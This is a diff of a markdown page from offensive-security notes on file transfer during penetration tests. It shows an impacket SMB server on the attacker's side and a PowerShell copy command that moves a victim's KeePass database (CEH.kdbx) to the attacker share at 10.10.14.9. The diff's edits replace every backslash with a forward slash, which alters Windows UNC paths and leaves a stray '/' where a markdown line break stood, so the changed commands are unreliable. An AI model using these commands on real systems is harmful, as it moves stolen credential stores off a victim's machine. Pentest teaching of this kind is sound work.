@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Offensive security notes for File Transfer, with practical commands,
   exploitation workflow, validation steps, and pentesting context.
@@ -102,7 +102,7 @@ smbserver.py share $(pwd) -smb2support
 Then access your SMB share at the following address:
 
 ```powershell
-copy \\10.10.10.10\share\file
+copy //10.10.10.10/share/file
 ```
 
 ## Windows to Linux File Transfer
@@ -113,11 +113,11 @@ We create an SMB server from our Linux machine to transfer the file. For this, w
 smbserver.py share $(pwd) -smb2support
 ```
 
-**Transfer from Windows**\
+**Transfer from Windows**/
 From the Windows target, copy the file to the attacker SMB share:
 
 ```powershell
-copy C:\Users\kohsuke\Documents\CEH.kdbx \\10.10.14.9\share\
+copy C:/Users/kohsuke/Documents/CEH.kdbx //10.10.14.9/share/
 ```
 
 <figure><img src="../.gitbook/assets/image (895).png" alt=""><figcaption></figcaption></figure>
